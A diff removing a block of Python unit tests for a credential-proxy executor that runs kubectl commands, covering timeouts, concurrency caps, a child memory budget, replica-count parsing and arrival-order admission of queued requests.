-        self.assertEqual("done\n", result.stdout)
-
-    def test_the_deadline_still_applies_while_a_caller_is_watched(self):
-        executor = self.fake_kubectl(
-            self.executor(timeout_seconds=30, kubectl_timeout_seconds=1), body="sleep 10"
-        )
-        ours, theirs = socket.socketpair()
-        self.addCleanup(ours.close)
-        self.addCleanup(theirs.close)
-
-        result = executor.execute(["kubectl", "get", "pods"], caller=ours)
-
-        self.assertTrue(result.timed_out)
-        self.assertFalse(result.abandoned)
-        self.assertEqual(124, result.exit_code)
-
-    def test_a_closed_caller_socket_runs_the_command_unwatched(self):
-        # Registering a dead descriptor must not fail the command; internal
-        # callers pass nothing and this is the same path.
-        executor = self.fake_kubectl(self.executor(), body="echo done")
-        ours, theirs = socket.socketpair()
-        theirs.close()
-        ours.close()
-
-        result = executor.execute(["kubectl", "get", "pods"], caller=ours)
-
-        self.assertEqual(0, result.exit_code)
-        self.assertEqual("done\n", result.stdout)
-
-    # ---- How many commands run at once ---------------------------------------
-
-    def test_the_concurrency_cap_is_read_from_the_environment(self):
-        # Through the argument parser, like the other bounds, so the operator's
-        # env entry reaches the executor the way the output cap does.
-        with mock.patch.dict(
-            os.environ, {credential_proxy.ENV_MAX_CONCURRENT_COMMANDS: "3"}
-        ), mock.patch.object(sys, "argv", ["credential_proxy.py"]):
-            self.assertEqual(3, credential_proxy.parse_args().max_concurrent_commands)
-        with mock.patch.dict(os.environ, {}, clear=False), mock.patch.object(
-            sys, "argv", ["credential_proxy.py"]
-        ):
-            os.environ.pop(credential_proxy.ENV_MAX_CONCURRENT_COMMANDS, None)
-            self.assertEqual(
-                credential_proxy.DEFAULT_MAX_CONCURRENT_COMMANDS,
-                credential_proxy.parse_args().max_concurrent_commands,
-            )
-        with self.assertRaises(ValueError):
-            self.executor(max_concurrent_commands=0)
-
-    def test_an_executor_without_a_limit_has_no_budget(self):
-        # Whatever cgroup the test runner is in: only `serve` derives the limit.
-        executor = self.executor()
-        self.assertIsNone(executor.memory_limit_bytes)
-        self.assertIsNone(executor.children_budget_bytes)
-        self.assertIsNone(executor.requests_the_budget_admits())
-
-    def test_the_budget_is_the_limit_less_the_resident_reserve(self):
-        mib = credential_proxy.MEBIBYTE
-        with self.assertLogs(credential_proxy.LOGGER, level="INFO") as logs:
-            executor = self.executor(memory_limit_bytes=1024 * mib, max_output_bytes=8 * mib)
-        self.assertEqual(1024 * mib, executor.memory_limit_bytes)
-        self.assertEqual((1024 - 192) * mib, executor.children_budget_bytes)
-        # 832 MiB against 128 MiB reserve + 6 x 8 MiB output per request = 176 MiB.
-        self.assertEqual(4, executor.requests_the_budget_admits())
-        self.assertTrue(
-            any("child memory budget enabled" in line and "admits 4" in line for line in logs.output),
-            logs.output,
-        )
-
-    def _admission_report(self, executor):
-        handler = types.SimpleNamespace(executor=executor, session_slots=credential_proxy.SessionSlots(2))
-        return CredentialProxyHandler._admission_report(handler)
-
-    def test_the_admission_report_at_the_default_limit_is_the_slot_cap(self):
-        mib = credential_proxy.MEBIBYTE
-        with self.assertLogs(credential_proxy.LOGGER, level="INFO"):
-            executor = self.executor(memory_limit_bytes=2048 * mib, max_output_bytes=8 * mib)
-        # 1,856 MiB over 176 MiB a request fits 10; the slot cap of 8 binds.
-        self.assertEqual(
-            {"slot_cap": 8, "budget_admits": 10, "admitted": 8, "interactive_cap": 7, "session_cap": 2},
-            self._admission_report(executor),
-        )
-
-    def test_the_admission_report_at_a_1gi_limit_is_the_budget(self):
-        mib = credential_proxy.MEBIBYTE
-        with self.assertLogs(credential_proxy.LOGGER, level="INFO"):
-            executor = self.executor(memory_limit_bytes=1024 * mib, max_output_bytes=8 * mib)
-        # GKE Autopilot without bursting, with a CR that sets a 1Gi request: the limit is the request, and 832 MiB fits 4.
-        self.assertEqual(
-            {"slot_cap": 8, "budget_admits": 4, "admitted": 4, "interactive_cap": 3, "session_cap": 2},
-            self._admission_report(executor),
-        )
-
-    def test_the_admission_report_without_a_budget_is_the_slot_cap(self):
-        executor = self.executor()
-        self.assertEqual(
-            {"slot_cap": 8, "budget_admits": None, "admitted": 8, "interactive_cap": 7, "session_cap": 2},
-            self._admission_report(executor),
-        )
-
-    def _report_with_replicas_file(self, content, executor=None):
-        """The admission report with the replicas file at a temporary path
-        holding ``content``; None writes no file."""
-        executor = executor or self.executor()
-        directory = tempfile.mkdtemp()
-        self.addCleanup(shutil.rmtree, directory)
-        path = os.path.join(directory, "replicas")
-        if content is not None:
-            Path(path).write_text(content, encoding="utf-8")
-        with mock.patch.dict(os.environ, {credential_proxy.EXEC_REPLICAS_FILE_ENV: path}):
-            return self._admission_report(executor)
-
-    def test_a_replica_count_adds_the_tiers_totals(self):
-        self.assertEqual(
-            {
-                "slot_cap": 8, "budget_admits": None, "admitted": 8, "interactive_cap": 7, "session_cap": 2,
-                "replicas": 2, "tier_admitted": 16, "tier_interactive_cap": 14,
-            },
-            self._report_with_replicas_file(" 2\n"),
-        )
-
-    def test_the_tiers_totals_are_the_admitted_count_below_the_slot_cap(self):
-        mib = credential_proxy.MEBIBYTE
-        with self.assertLogs(credential_proxy.LOGGER, level="INFO"):
-            executor = self.executor(memory_limit_bytes=1024 * mib, max_output_bytes=8 * mib)
-        # The 1Gi budget admits 4 of the 8 slots, so each total is the admitted count's, not the slot cap's.
-        self.assertEqual(
-            {
-                "slot_cap": 8, "budget_admits": 4, "admitted": 4, "interactive_cap": 3, "session_cap": 2,
-                "replicas": 2, "tier_admitted": 8, "tier_interactive_cap": 6,
-            },
-            self._report_with_replicas_file("2", executor),
-        )
-
-    def test_a_replica_count_above_the_crs_bound_is_held_to_it(self):
-        report = self._report_with_replicas_file("40")
-        self.assertEqual(credential_proxy.EXEC_REPLICAS_MAX, report["replicas"])
-        self.assertEqual(8 * credential_proxy.EXEC_REPLICAS_MAX, report["tier_admitted"])
-        self.assertEqual(7 * credential_proxy.EXEC_REPLICAS_MAX, report["tier_interactive_cap"])
-
-    def test_no_usable_replica_count_adds_no_tier_keys(self):
-        per_replica = {"slot_cap": 8, "budget_admits": None, "admitted": 8, "interactive_cap": 7, "session_cap": 2}
-        executor = self.executor()
-        for name, content in {
-            "missing": None, "empty": "", "blank": " \n", "text": "abc", "zero": "0", "negative": "-1",
-            "a sign": "+2", "an underscore": "1_0", "a fraction": "2.5",
-        }.items():
-            with self.subTest(case=name), self.assertNoLogs(credential_proxy.LOGGER, level="INFO"):
-                self.assertEqual(per_replica, self._report_with_replicas_file(content, executor))
-
-    def test_an_unreadable_replicas_file_adds_no_tier_keys(self):
-        directory = tempfile.mkdtemp()
-        self.addCleanup(shutil.rmtree, directory)
-        not_utf8 = os.path.join(directory, "not-utf8")
-        Path(not_utf8).write_bytes(b"\xff2")
-        executor = self.executor()
-        for name, path in {"a directory": directory, "not UTF-8": not_utf8}.items():
-            with self.subTest(case=name), mock.patch.dict(os.environ, {credential_proxy.EXEC_REPLICAS_FILE_ENV: path}), \
-                    self.assertNoLogs(credential_proxy.LOGGER, level="INFO"):
-                self.assertNotIn("replicas", self._admission_report(executor))
-
-    def test_the_replicas_file_is_the_default_path_unless_the_variable_names_another(self):
-        directory = tempfile.mkdtemp()
-        self.addCleanup(shutil.rmtree, directory)
-        default, named = os.path.join(directory, "default"), os.path.join(directory, "named")
-        Path(default).write_text("2", encoding="utf-8")
-        Path(named).write_text("3", encoding="utf-8")
-        executor = self.executor()
-        environ = {k: v for k, v in os.environ.items() if k != credential_proxy.EXEC_REPLICAS_FILE_ENV}
-        with mock.patch.object(credential_proxy, "EXEC_REPLICAS_FILE", default):
-            with mock.patch.dict(os.environ, environ, clear=True):
-                self.assertEqual(2, self._admission_report(executor)["replicas"])
-            with mock.patch.dict(os.environ, {credential_proxy.EXEC_REPLICAS_FILE_ENV: named}):
-                self.assertEqual(3, self._admission_report(executor)["replicas"])
-        self.assertEqual("/etc/credential-proxy-exec-tier/replicas", credential_proxy_client.EXEC_REPLICAS_FILE)
-
-    def test_a_missing_limit_is_logged_once_at_startup(self):
-        with self.assertLogs(credential_proxy.LOGGER, level="INFO") as logs:
-            self.executor(memory_limit_bytes=None)
-        self.assertTrue(any("child memory budget disabled" in line for line in logs.output), logs.output)
-
-    def test_a_limit_under_the_floor_disables_the_budget_with_a_warning(self):
-        # Autopilot without bursting sets limits equal to requests, so the
-        # proxy's limit there is its memory request; at 512Mi, under the
-        # floor, a budget derived from it would admit one request at a time,
-        # worse than slot-only admission.
-        mib = credential_proxy.MEBIBYTE
-        with self.assertLogs(credential_proxy.LOGGER, level="WARNING") as logs:
-            executor = self.executor(memory_limit_bytes=512 * mib, max_output_bytes=8 * mib)
-        self.assertEqual(512 * mib, executor.memory_limit_bytes)
-        self.assertIsNone(executor.children_budget_bytes)
-        self.assertIsNone(executor.requests_the_budget_admits())
-        warning = [line for line in logs.output if "under the floor" in line]
-        self.assertEqual(1, len(warning), logs.output)
-        self.assertIn("512 MiB", warning[0])
-        self.assertIn("544 MiB", warning[0])
-        # Slot-only admission, as today: a reservation neither waits nor counts.
-        self.hold_a_slot(executor, seconds=1)
-        with executor.reserve_child_memory():
-            self.assertEqual(0, executor.reserved_bytes)
-
-    def test_a_limit_at_the_floor_enables_the_budget_for_two(self):
-        mib = credential_proxy.MEBIBYTE
-        floor = credential_proxy.child_memory_budget_floor_bytes(8 * mib)
-        self.assertEqual(544 * mib, floor)
-        self.assertEqual(credential_proxy.CHILD_MEMORY_BUDGET_FLOOR_BYTES_AT_DEFAULT_CAP, floor)
-        executor = self.executor(memory_limit_bytes=floor, max_output_bytes=8 * mib)
-        self.assertEqual(2, executor.requests_the_budget_admits())
-        self.assertIsNotNone(executor.children_budget_bytes)
-
-    def test_slots_are_granted_in_arrival_order(self):
-        # Under sustained saturation the request that has waited longest must
-        # be the next served, and the one refused after the wait must be the
-        # one that waited it: a semaphore's lapsing timed acquire rejoins at
-        # the back and does neither. The holder keeps its slot until told to
-        # let go, so the four are queued before any can be admitted, however
-        # slowly the runner starts threads.
-        executor = self.executor(max_concurrent_commands=1)
-        release = threading.Event()
-        held = threading.Event()
-
-        def hold():
-            with executor.request_slot():
-                held.set()
-                release.wait(10)
-
-        holder = threading.Thread(target=hold)
-        holder.start()
-        self.addCleanup(holder.join)
-        self.assertTrue(held.wait(5), "the slot holder never got its slot")
-        admitted = []
-        lock = threading.Lock()
-
-        def wait_in_line(label):
-            with executor.request_slot():
-                with lock:
-                    admitted.append(label)
-
-        threads = []
-        for index, label in enumerate(("first", "second", "third", "fourth")):
-            thread = threading.Thread(target=wait_in_line, args=(label,))
-            thread.start()
-            threads.append(thread)
-            # Each joins the queue before the next is started, so arrival
-            # order is known rather than raced.
-            deadline = time.monotonic() + 5
-            while executor.queued_requests < index + 1:
-                if time.monotonic() > deadline:
-                    self.fail(f"{label} never joined the queue")
-                time.sleep(0.01)
-        release.set()
-        for thread in threads:
-            thread.join()
-
-        self.assertEqual(["first", "second", "third", "fourth"], admitted)
-
-    def hold_a_slot(self, executor, seconds):
-        """Hold a request slot for `seconds` on another thread; return once held.
-
-        The holder sets an event once it has the slot, so the caller waits on
-        the fact rather than on a sleep that a loaded runner can outrun.
-        """
-        held = threading.Event()
-
-        def hold():
-            with executor.request_slot():
-                held.set()
-                time.sleep(seconds)
-
-        thread = threading.Thread(target=hold)
-        thread.start()
-        self.addCleanup(thread.join)
-        self.assertTrue(held.wait(5), "the slot holder never got its slot")
-        return thread
-
-    def test_a_request_past_the_cap_waits_for_a_slot(self):
-        executor = self.executor(max_concurrent_commands=1)
-        self.hold_a_slot(executor, seconds=1)
-
-        started = time.monotonic()
-        with executor.request_slot():
-            waited = time.monotonic() - started
-
-        # It was admitted after the holder finished, not beside it.
-        self.assertGreaterEqual(waited, 0.5)
-
-    def test_a_request_that_waits_too_long_for_a_slot_is_refused(self):
-        executor = self.executor(max_concurrent_commands=1)
-        holder = self.hold_a_slot(executor, seconds=2)
-
-        with mock.patch.object(credential_proxy, "COMMAND_SLOT_WAIT_SECONDS", 0.2):
-            with self.assertRaises(credential_proxy.CommandSlotUnavailable) as raised:
-                with executor.request_slot():
-                    self.fail("a slot was granted while the holder still had it")
-
-        self.assertIn("limit of 1 concurrent commands", str(raised.exception))
-        self.assertIn("without reaching a free slot", str(raised.exception))
-        # The refusal released nothing it did not hold: the slot is still the
-        # holder's, and comes back when it ends.
-        holder.join()
-        with executor.request_slot():
-            pass
-
-    def test_a_wait_for_a_slot_is_logged(self):
-        # The log line is what an operator sizing the cap reads; the command's
-        # own duration does not include the wait, since `_execute` starts its
-        # clock after admission.
-        executor = self.executor(max_concurrent_commands=1)
-        self.hold_a_slot(executor, seconds=2)
-
-        queued_at = time.monotonic()
-        with mock.patch.object(credential_proxy, "COMMAND_SLOT_WAIT_LOG_MS", 100):
-            with self.assertLogs(credential_proxy.LOGGER, level="INFO") as logs:
-                with executor.request_slot():
-                    waited_ms = (time.monotonic() - queued_at) * 1000
-                    result = executor.execute_internal(["/bin/echo", "after the wait"])
-
-        self.assertTrue(
-            any("request waited" in line and "for a slot" in line for line in logs.output)
-        )
-        # Measured against the wait rather than a fixed bound: a loaded runner
-        # can take half a second to fork an echo, but never the two seconds the
-        # command would report if its clock had started in the queue.
-        self.assertGreater(waited_ms, 1000)
-        self.assertLess(result.duration_ms, waited_ms / 2)
-
-    # ---- The child memory budget at admission (design §2.2, §2.3) ----------
-
-    def budgeted(self, admits, max_concurrent_commands=8, max_output_bytes=1024):
-        """An executor whose budget admits exactly `admits` slot-taking requests."""
-        per_request = (
-            credential_proxy.REQUEST_CHILD_MEMORY_RESERVE_BYTES
-            + credential_proxy.OUTPUT_COPIES_PER_COMMAND * max_output_bytes
-        )
-        limit = (
-            credential_proxy.BROKER_RESIDENT_RESERVE_BYTES
-            + admits * per_request
-        )
-        # A budget for one is under the production floor and would be treated
-        # as absent; the floor is lowered for construction only, so the
-        # admission tests can hold the one reservation that blocks the next.
-        floor = min(admits, credential_proxy.BUDGET_MINIMUM_ADMITTED_REQUESTS)
-        with mock.patch.object(credential_proxy, "BUDGET_MINIMUM_ADMITTED_REQUESTS", floor):
-            executor = self.executor(
-                max_concurrent_commands=max_concurrent_commands,
-                max_output_bytes=max_output_bytes,
-                memory_limit_bytes=limit,
-            )
-        self.assertEqual(admits, executor.requests_the_budget_admits())
-        return executor
-
-    def test_a_request_that_fits_a_slot_but_not_the_budget_waits(self):
-        # Eight slots, a budget for one: the second request waits for the
-        # first's reservation, not for a slot.
-        executor = self.budgeted(admits=1)
-        self.hold_a_slot(executor, seconds=1)
-        self.assertEqual(credential_proxy.REQUEST_CHILD_MEMORY_RESERVE_BYTES, executor.reserved_bytes)
-
-        started = time.monotonic()
-        with executor.request_slot():
-            waited = time.monotonic() - started
-        self.assertGreaterEqual(waited, 0.5)
-        self.assertEqual(0, executor.reserved_bytes)
-
-    def test_a_request_still_waiting_at_the_bound_is_refused_naming_the_budget(self):
-        executor = self.budgeted(admits=1)
-        holder = self.hold_a_slot(executor, seconds=2)
-
-        with mock.patch.object(credential_proxy, "COMMAND_SLOT_WAIT_SECONDS", 0.2):
-            with self.assertRaises(credential_proxy.CommandSlotUnavailable) as raised:
-                with executor.request_slot():
-                    self.fail("admitted past the budget")
-        message = str(raised.exception)
-        self.assertIn("memory budget", message)
-        self.assertIn("128 MiB reserved", message)
-        self.assertIn("MiB of output allowance for 1 requests", message)
-        self.assertNotIn("concurrent commands", message)
-        holder.join()
-        with executor.request_slot():
-            pass
-
-    def test_the_output_term_is_charged_for_slots_in_use_not_the_cap(self):
-        _without_interactive_headroom(self)
-        # Budget for exactly two requests at a 1 KiB cap. With the output
-        # allowance charged for the cap of eight up front, the first request
-        # would cost 128 MiB + 8 x 6 KiB and the second would not fit, since
-        # the budget holds only 2 x (128 MiB + 6 KiB).
-        executor = self.budgeted(admits=2, max_concurrent_commands=8)
-        release = threading.Event()
-        held = []
-
-        def hold():
-            with executor.request_slot():
-                held.append(1)
-                release.wait(5)
-
-        threads = [threading.Thread(target=hold) for _ in range(2)]
-        for thread in threads:
-            thread.start()
-            self.addCleanup(thread.join)
-        self.addCleanup(release.set)
-        deadline = time.monotonic() + 5
-        while len(held) < 2 and time.monotonic() < deadline:
-            time.sleep(0.01)
-        self.assertEqual(2, len(held), "two requests should fit the budget at once")
-        self.assertEqual(2 * credential_proxy.REQUEST_CHILD_MEMORY_RESERVE_BYTES, executor.reserved_bytes)
-        release.set()
-
-    def test_four_requests_fit_at_the_defaults_and_a_fifth_waits(self):
-        _without_interactive_headroom(self)
-        # Design §2.2: a 1024 MiB limit and an 8 MiB output cap leave 832 MiB
-        # for children, four requests of 128 + 6 x 8 MiB. Without the
-        # slots-in-use output term a fifth would fit (5 x 128 = 640 <= 832).
-        mib = credential_proxy.MEBIBYTE
-        executor = self.executor(
-            memory_limit_bytes=1024 * mib, max_output_bytes=8 * mib, max_concurrent_commands=8
-        )
-        self.assertEqual(4, executor.requests_the_budget_admits())
-        release = threading.Event()
-        held = []
-
-        def hold():
-            with executor.request_slot():
-                held.append(1)
-                release.wait(5)
-
-        threads = [threading.Thread(target=hold) for _ in range(4)]
-        for thread in threads:
-            thread.start()
-            self.addCleanup(thread.join)
-        self.addCleanup(release.set)
-        deadline = time.monotonic() + 5
-        while len(held) < 4 and time.monotonic() < deadline:
-            time.sleep(0.01)
-        self.assertEqual(4, executor.slots_in_use)
-
-        with mock.patch.object(credential_proxy, "COMMAND_SLOT_WAIT_SECONDS", 0.2):
-            with self.assertRaises(credential_proxy.CommandSlotUnavailable) as raised:
-                with executor.request_slot():
-                    self.fail("a fifth request was admitted at the defaults")
-        self.assertIn("memory budget", str(raised.exception))
-        release.set()
-
-    def test_a_wait_for_the_budget_is_logged(self):
-        executor = self.budgeted(admits=1)
-        self.hold_a_slot(executor, seconds=2)
-        with mock.patch.object(credential_proxy, "COMMAND_SLOT_WAIT_LOG_MS", 100):
-            with self.assertLogs(credential_proxy.LOGGER, level="INFO") as logs:
-                with executor.request_slot():
-                    pass
-        self.assertTrue(
-            any("for memory budget" in line and "128 MiB reserved for children" in line for line in logs.output),
-            logs.output,
-        )
-
-    def test_a_wait_behind_a_budget_held_head_is_logged_as_the_budget(self):
-        _without_interactive_headroom(self)
-        # Two slots of eight in use fill the budget: the head waits for it and
-        # the slot taker behind it never sees the slot cap full. Both are
-        # admitted on the one wake that frees the budget, and neither wait was
-        # for a slot.
-        executor = self.budgeted(admits=2)
-        release = threading.Event()
-        self.hold_a_slot_until(executor, release)
-        self.hold_a_slot_until(executor, release)
-        with mock.patch.object(credential_proxy, "COMMAND_SLOT_WAIT_LOG_MS", 100), \
-             self.assertLogs(credential_proxy.LOGGER, level="INFO") as logs:
-            head = self.queue_a_slot_taker(executor)
-            behind = self.queue_a_slot_taker(executor)
-            time.sleep(3 * credential_proxy.COMMAND_SLOT_POLL_SECONDS)
-            release.set()
-            head.join(5)
-            behind.join(5)
-        waits = [line for line in logs.output if "request waited" in line]
-        self.assertEqual(2, len(waits), logs.output)
-        self.assertTrue(all("for memory budget" in line for line in waits), waits)
-        self.assertFalse(any("slots were busy" in line for line in waits), waits)
-
-    def test_a_request_queued_behind_a_budget_held_head_is_refused_naming_the_budget(self):
-        # Eight slots, one in use: the head waits for the budget, and the
-        # request behind it never reaches the head. The slot cap held neither.
-        executor = self.budgeted(admits=1)
-        holder = self.hold_a_slot(executor, seconds=2)
-        head_refused = []
-
-        def head():
-            try:
-                with executor.request_slot():
-                    pass
-            except credential_proxy.CommandSlotUnavailable as error:
-                head_refused.append(str(error))
-
-        with mock.patch.object(credential_proxy, "COMMAND_SLOT_WAIT_SECONDS", 0.6):
-            head_thread = threading.Thread(target=head)
-            head_thread.start()
-            deadline = time.monotonic() + 5
-            while executor.queued_requests < 1:
-                if time.monotonic() > deadline:
-                    self.fail("the head never joined the queue")
-                time.sleep(0.01)
-            with mock.patch.object(credential_proxy, "COMMAND_SLOT_WAIT_SECONDS", 0.2):
-                with self.assertRaises(credential_proxy.CommandSlotUnavailable) as raised:
-                    with executor.request_slot():
-                        self.fail("admitted past the budget")
-            head_thread.join()
-        message = str(raised.exception)
-        self.assertIn("memory budget", message)
-        self.assertNotIn("concurrent commands", message)
-        self.assertEqual(1, executor.slots_in_use)
-        holder.join()
-
-    def queue_a_slot_taker(self, executor, refused=None, interactive=False):
-        """Queue a slot-taking request on another thread and return once it
-        is in the queue; a refusal at the bound is recorded in `refused`."""
-
-        def head():
-            try:
-                with executor.request_slot(interactive=interactive):
-                    pass
-            except credential_proxy.CommandSlotUnavailable as error:
-                if refused is not None:
-                    refused.append(str(error))
-
-        queued_before = executor.queued_requests
-        thread = threading.Thread(target=head)
-        thread.start()
-        self.addCleanup(thread.join)
-        deadline = time.monotonic() + 5
-        while executor.queued_requests <= queued_before:
-            if time.monotonic() > deadline:
-                self.fail("the slot taker never joined the queue")
-            time.sleep(0.01)
-        return thread
-
-    def hold_a_slot_until(self, executor, release):
-        """Hold a request slot on another thread until `release` is set."""
-        held = threading.Event()
-
-        def hold():
-            with executor.request_slot():
-                held.set()
-                release.wait(5)
-
-        thread = threading.Thread(target=hold)
-        thread.start()
-        self.addCleanup(thread.join)
-        self.addCleanup(release.set)
-        self.assertTrue(held.wait(5), "the slot holder never got its slot")
-        return thread
-
-    def test_a_reservation_is_admitted_past_a_head_the_slot_cap_holds(self):
-        # One slot, a budget for eight: the head waits for the slot cap only,
-        # so the slot-less reservation behind it, which fits, goes first.
-        executor = self.budgeted(admits=8, max_concurrent_commands=1)
-        release = threading.Event()
-        self.hold_a_slot_until(executor, release)
-        self.queue_a_slot_taker(executor)
-
-        started = time.monotonic()
-        with executor.reserve_child_memory():
-            self.assertLess(time.monotonic() - started, 0.5)
-            self.assertEqual(1, executor.queued_requests, "the head should still be queued")
-            self.assertEqual(1, executor.slots_in_use)
-            self.assertEqual(2 * credential_proxy.REQUEST_CHILD_MEMORY_RESERVE_BYTES, executor.reserved_bytes)
-        release.set()
-
-    def test_a_reservation_queued_behind_a_slot_held_head_is_admitted_past_it(self):
-        # Same shape, with the head refused at its own bound: the reservation
-        # never waits for it and is never refused.
-        executor = self.budgeted(admits=8, max_concurrent_commands=1)
-        release = threading.Event()
-        self.hold_a_slot_until(executor, release)
-        refused = []
-        with mock.patch.object(credential_proxy, "COMMAND_SLOT_WAIT_SECONDS", 0.6):
-            head_thread = self.queue_a_slot_taker(executor, refused)
-            with mock.patch.object(credential_proxy, "COMMAND_SLOT_WAIT_SECONDS", 0.2):
-                with executor.reserve_child_memory():
-                    self.assertEqual(1, executor.queued_requests)
-            head_thread.join()
-        self.assertEqual(1, len(refused))
-        self.assertIn("1 concurrent commands", refused[0])
-        self.assertEqual(1, executor.slots_in_use)
-        release.set()
-
-    def test_a_fitting_reservation_keeps_its_place_behind_a_budget_held_head(self):
-        # Eight slots, one in flight. The budget is one slot-taker's worth plus
-        # one reservation and a byte: the next slot-taker (which also carries
-        # an output allowance) does not fit, the reservation behind it does.
-        # Admitting the reservation would take budget the head is waiting for.
-        mib = credential_proxy.MEBIBYTE
-        executor = self.budgeted(admits=1, max_output_bytes=mib)
-        executor.children_budget_bytes += credential_proxy.REQUEST_CHILD_MEMORY_RESERVE_BYTES + 1
-        release = threading.Event()
-        self.hold_a_slot_until(executor, release)
-        self.assertFalse(executor._fits_budget(takes_slot=True))
-        self.assertTrue(executor._fits_budget(takes_slot=False))
-        with mock.patch.object(credential_proxy, "COMMAND_SLOT_WAIT_SECONDS", 2):
-            self.queue_a_slot_taker(executor)
-            with mock.patch.object(credential_proxy, "COMMAND_SLOT_WAIT_SECONDS", 0.3):
-                with self.assertRaises(credential_proxy.CommandSlotUnavailable) as raised:
-                    with executor.reserve_child_memory():
-                        self.fail("admitted ahead of a head the budget holds")
-            release.set()
-        message = str(raised.exception)
-        self.assertIn("admission queue is held by requests waiting for its child memory budget", message)
-        self.assertIn("waited 0.3s behind them", message)
-        self.assertNotIn("without fitting", message)
-        self.assertNotIn("concurrent commands", message)
-
-    def test_a_fitting_reservation_keeps_its_place_behind_an_interactive_head_the_budget_holds(self):
-        # The pressure clamp is on: a background command holds the one slot
-        # the clamp leaves, and the interactive head has the reserved slot
-        # free, so what holds it is the budget (one slot-taker's worth plus
-        # one reservation and a byte). The reservation behind it fits, and
-        # admitting it would take the budget the head is waiting for; the
-        # cap it is read against is the head's own, not the background cap.
-        mib = credential_proxy.MEBIBYTE
-        executor = self.budgeted(admits=1, max_output_bytes=mib)
-        executor.children_budget_bytes += credential_proxy.REQUEST_CHILD_MEMORY_RESERVE_BYTES + 1
-        executor.watermark_gate = types.SimpleNamespace(clamps_concurrency=True)
-        self.assertEqual(1, executor._effective_cap())
-        self.assertEqual(2, executor._effective_cap(interactive=True))
-        release = threading.Event()
-        self.hold_a_slot_until(executor, release)
-        self.assertFalse(executor._fits_budget(takes_slot=True))
-        self.assertTrue(executor._fits_budget(takes_slot=False))
-        with mock.patch.object(credential_proxy, "COMMAND_SLOT_WAIT_SECONDS", 2):
-            self.queue_a_slot_taker(executor, interactive=True)
-            with mock.patch.object(credential_proxy, "COMMAND_SLOT_WAIT_SECONDS", 0.3):
-                with self.assertRaises(credential_proxy.CommandSlotUnavailable) as raised:
-                    with executor.reserve_child_memory():
-                        self.fail("admitted ahead of an interactive head the budget holds")
-            self.assertEqual(1, executor.queued_requests, "the interactive head should still be queued")
-            release.set()
-        message = str(raised.exception)
-        self.assertIn("admission queue is held by requests waiting for its child memory budget", message)
-        self.assertIn("waited 0.3s behind them", message)
-
-    def test_a_reservation_that_does_not_fit_is_not_admitted_past_a_slot_held_head(self):
-        # One slot, a budget for one: the head waits for the slot cap, but the
-        # reservation behind it does not fit the budget either, so it waits
-        # and is refused naming the budget.
-        executor = self.budgeted(admits=1, max_concurrent_commands=1)
-        release = threading.Event()
-        self.hold_a_slot_until(executor, release)
-        self.assertFalse(executor._fits_budget(takes_slot=False))
-        with mock.patch.object(credential_proxy, "COMMAND_SLOT_WAIT_SECONDS", 2):
-            self.queue_a_slot_taker(executor)
-            with mock.patch.object(credential_proxy, "COMMAND_SLOT_WAIT_SECONDS", 0.3):
-                with self.assertRaises(credential_proxy.CommandSlotUnavailable) as raised:
-                    with executor.reserve_child_memory():
-                        self.fail("admitted past the budget")
-            release.set()
-        message = str(raised.exception)
-        self.assertIn("child memory budget", message)
-        self.assertIn("without fitting", message)
-        self.assertNotIn("admission queue", message)
-
-    @staticmethod
-    def wait_for_a_slot(executor):
-        """Queue for a slot and let it go at once; a refusal is fine."""
-        try:
-            with executor.request_slot():
-                pass
-        except credential_proxy.CommandSlotUnavailable:
-            pass
-
-    def test_a_slot_less_reservation_skips_the_queue_when_the_budget_is_off(self):
-        # Disabled, admission is by slot alone: a route that takes no slot
-        # never waits, however full the slots are.
-        executor = self.executor(max_concurrent_commands=1)
-        self.assertIsNone(executor.children_budget_bytes)
-        self.hold_a_slot(executor, seconds=2)
-        waiter = threading.Thread(target=self.wait_for_a_slot, args=(executor,))
-        waiter.start()
-        self.addCleanup(waiter.join)
-        deadline = time.monotonic() + 5
-        while executor.queued_requests < 1:
-            if time.monotonic() > deadline:
-                self.fail("the slot taker never joined the queue")
-            time.sleep(0.01)
-        started = time.monotonic()
-        with executor.reserve_child_memory():
-            self.assertTrue(getattr(executor._request_budget, "reserved", False))
-            self.assertEqual(1, executor.queued_requests)
-            self.assertEqual(0, executor.reserved_bytes)
-        self.assertLess(time.monotonic() - started, 0.5)
-        self.assertFalse(getattr(executor._request_budget, "reserved", False))
-
-    def test_a_request_too_large_for_an_empty_budget_is_admitted_with_one_warning(self):
-        # The degenerate case (§2.3): a budget so small that nothing fits must
-        # not refuse every command forever. A limit that small is under the
-        # floor and disables the budget at construction, so this branch is
-        # defensive, reachable only if the resident reserve or the cost move at
-        # runtime; the test lowers the budget after construction to reach it.
-        executor = self.budgeted(admits=2)
-        executor.children_budget_bytes = executor._request_cost_bytes(takes_slot=True) - 1
-        self.assertEqual(0, executor.requests_the_budget_admits())
-        with self.assertLogs(credential_proxy.LOGGER, level="WARNING") as logs:
-            with executor.request_slot():
-                pass
-            with executor.request_slot():
-                pass
-        warnings = [line for line in logs.output if "exceeds the child memory budget" in line]
-        self.assertEqual(1, len(warnings), logs.output)
-
-    def test_a_slot_less_reservation_joins_the_same_queue(self):
-        # The forge refresh route reserves without a slot (§2.1); it waits in
-        # arrival order behind slot takers, except past those that only the
-        # full slot cap holds, and is released with the block.
-        executor = self.budgeted(admits=1)
-        self.hold_a_slot(executor, seconds=1)
-        started = time.monotonic()
-        with executor.reserve_child_memory():
-            self.assertTrue(getattr(executor._request_budget, "reserved", False))
-            self.assertEqual(credential_proxy.REQUEST_CHILD_MEMORY_RESERVE_BYTES, executor.reserved_bytes)
-            self.assertEqual(0, executor.slots_in_use)
-            waited = time.monotonic() - started
-        self.assertGreaterEqual(waited, 0.5)
-        self.assertEqual(0, executor.reserved_bytes)
-        self.assertFalse(getattr(executor._request_budget, "reserved", False))
-
-    def test_a_reservation_is_released_when_the_block_raises(self):
-        executor = self.budgeted(admits=1)
-        with self.assertRaises(RuntimeError):
-            with executor.request_slot():
-                raise RuntimeError("the command blew up")
-        self.assertEqual(0, executor.reserved_bytes)
-        self.assertEqual(0, executor.slots_in_use)
-
-    def test_a_caller_that_hangs_up_while_queued_for_the_budget_is_dropped(self):
-        executor = self.budgeted(admits=1)
-        self.hold_a_slot(executor, seconds=3)
-        ours, theirs = socket.socketpair()
-        self.addCleanup(ours.close)
-
-        def hang_up():
-            time.sleep(0.3)
-            theirs.close()
-
-        threading.Thread(target=hang_up, daemon=True).start()
-        started = time.monotonic()
-        with self.assertRaises(credential_proxy.CallerHungUp):
-            with executor.request_slot(caller=ours):
-                self.fail("admitted a caller that had hung up")
-
